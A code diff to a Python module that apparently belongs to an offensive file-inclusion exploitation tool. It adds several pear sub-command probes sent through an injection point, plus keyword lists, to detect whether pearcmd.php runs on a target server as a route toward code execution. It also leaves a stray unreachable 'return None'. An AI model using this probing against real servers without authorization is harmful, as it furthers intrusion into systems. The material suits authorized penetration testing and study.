@@ -128,16 +128,31 @@ class PearcmdTechnique(BaseTechnique):
 
     # Keywords that appear in pearcmd.php output when it is actually
     # *executed* by PHP (register_argc_argv = On).
-    # Covers help output, `list` output, and `list-channels` output.
+    # Uses generic identifiers that are hard-coded in pearcmd across
+    # all versions, not version-specific strings.
     _EXEC_KEYWORDS = (
+        # help output (GET mode — help goes to stderr in POST)
         'commands:',
         'pear help',
         'type "pear help',
         'usage: pear',
         'pear version',
+        # list output
         'installed packages',
+        # list-channels output
         'registered channels',
-        'pear.php.net',
+        # config-show output (config key names, fixed in source)
+        'php_dir',
+        'bin_dir',
+    )
+
+    # Probe commands to try in POST mode.  Each may be individually
+    # disabled or restricted, so we try several to avoid false
+    # negatives.  help is omitted because it outputs to stderr.
+    _POST_PROBE_COMMANDS = (
+        '+list-channels',
+        '+list',
+        '+config-show',
     )
 
     # Patterns that indicate pearcmd.php source code is being
@@ -159,12 +174,16 @@ class PearcmdTechnique(BaseTechnique):
                 f"testing pearcmd.php at '{path}'")
 
             if http_method == 'POST':
-                resp = self._send_pearcmd_request(
-                    path, '+list-channels', parts, injection_index,
-                    http_method)
-            else:
-                resp, _ = self._inject_payload(
-                    path, injection_index, parts, http_method)
+                found = self._probe_pearcmd_post(
+                    path, parts, injection_index, http_method)
+                if found == 'Q':
+                    return 'Q'
+                if found:
+                    return path
+                continue
+
+            resp, _ = self._inject_payload(
+                path, injection_index, parts, http_method)
 
             if resp == 'Q':
                 return 'Q'
@@ -186,6 +205,39 @@ class PearcmdTechnique(BaseTechnique):
                 continue
 
         self.logger.info("pearcmd.php not found or not executable")
+
+    def _probe_pearcmd_post(self, path, parts, injection_index,
+                            http_method):
+        """Try multiple probe commands to detect pearcmd via POST.
+
+        Returns ``True`` if executable, ``'Q'`` on quit, ``False``
+        otherwise.  Each probe is a different pear sub-command so
+        that a single disabled command does not cause a false negative.
+        """
+        for probe in self._POST_PROBE_COMMANDS:
+            resp = self._send_pearcmd_request(
+                path, probe, parts, injection_index, http_method)
+
+            if resp == 'Q':
+                return 'Q'
+            if resp == '' or not resp:
+                continue
+
+            body = resp.body.lower()
+
+            if any(kw in body for kw in self._EXEC_KEYWORDS):
+                self.logger.info(
+                    f"pearcmd.php found and executable at '{path}'",
+                    bold=True)
+                return True
+
+            if any(kw in body for kw in self._SOURCE_KEYWORDS):
+                self.logger.info(
+                    f"pearcmd.php exists at '{path}' but is "
+                    f"read-only (source code displayed, not executed)")
+                return False
+
+        return False
         return None
 
     # ------------------------------------------------------------------
